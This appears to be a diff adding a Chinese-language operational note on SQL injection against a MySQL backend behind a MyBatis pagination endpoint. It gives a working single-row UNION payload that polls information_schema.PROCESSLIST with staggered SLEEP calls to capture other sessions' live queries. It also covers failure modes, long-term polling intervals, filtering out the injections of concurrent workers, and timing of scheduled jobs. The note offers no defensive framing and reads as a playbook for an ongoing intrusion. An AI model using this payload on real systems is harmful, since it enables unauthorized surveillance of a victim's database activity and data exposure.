@@ -1,0 +1,18 @@
+适用：MySQL 后端 + 可 UNION 的注入点（本环境为 MyBatis 分页接口，注入在 WHERE 条件上，且后端先跑 COUNT 再跑数据查询）。
+
+失败形态：pageType 用多行 `UNION ALL SELECT ... UNION ALL SELECT ...` 时，接口返回 {"code":"0","data":{"records":[],"total":0}}——因为 COUNT 查询被注入后类型/行数不匹配静默报错，主查询也被跳过。单行 UNION 正常。
+
+可行形态（单行 + 多段快照）：
+  x' OR 1=2 UNION SELECT 1,CONVERT((CONCAT_WS('|',
+     (SELECT SLEEP(0.05)), CONCAT('[00]',(SELECT GROUP_CONCAT(CONCAT_WS(':',ID,HOST,REPLACE(LEFT(INFO,200),CHAR(10),' ')) SEPARATOR ' ## ') FROM information_schema.PROCESSLIST WHERE INFO IS NOT NULL AND ID<>CONNECTION_ID())),
+     (SELECT SLEEP(0.05)), CONCAT('[01]',(...same...)),
+     ... N=60 ...
+  )) USING utf8mb4),NULL,NULL,NULL,NULL,NULL,NULL #
+
+效果：60 段 × 0.05s ≈ 3.0–3.5s 的单请求窗口，段间 50ms 错开，等效 20Hz 采样 PROCESSLIST；单发间隔 ≥6s 即可长期轮询。首尾各塞一段 `SELECT MAX(update_at) FROM <预警表>` 可兼做定时作业预警。
+
+解析注意：
+- 自己与并发 worker 的注入语句会出现在 PROCESSLIST 里（INFO 含 'UNION SELECT 1,CONVERT'），要过滤。
+- GROUP_CONCAT 默认 1024 字节截断（@@group_concat_max_len=1024），活动语句多时要分段/限长。
+
+灵敏度（重要）：单行 UPDATE/INSERT 执行时间 ~1ms，与采样占空比相乘后几乎抓不到；本法只适合抓**高频**（秒级重跑的价格源、定时轮询）或**长时**（慢查询、锁等待）语句。阴性结论必须用数据侧（目标表 MAX(created_at)/MAX(updated_at) 计数）佐证，不能只凭"没采到"。
